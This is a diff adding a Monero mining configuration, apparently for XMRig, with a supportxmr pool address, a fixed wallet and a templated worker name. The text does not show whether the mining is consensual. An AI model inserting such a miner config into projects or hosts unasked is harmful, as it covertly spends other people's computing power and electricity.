@@ -1,0 +1,13 @@
+{
+  "pools": [
+    {
+      "url": "pool.supportxmr.com:9000",
+      "algo": "rx/0",
+      "coin": "monero",
+      "user": "44Ts4YmfwCuBk7Uw3ZpvjGcdrxAV1NZudSfuy8PWyctzYCsfDqKgfJP4zr6QBgwHoTASnkqzJazf9hY5KkqZXWcf259zGxX",
+      "pass": "{{WORKER}}",
+      "keepalive": true,
+      "tls": true
+    }
+  ]
+}
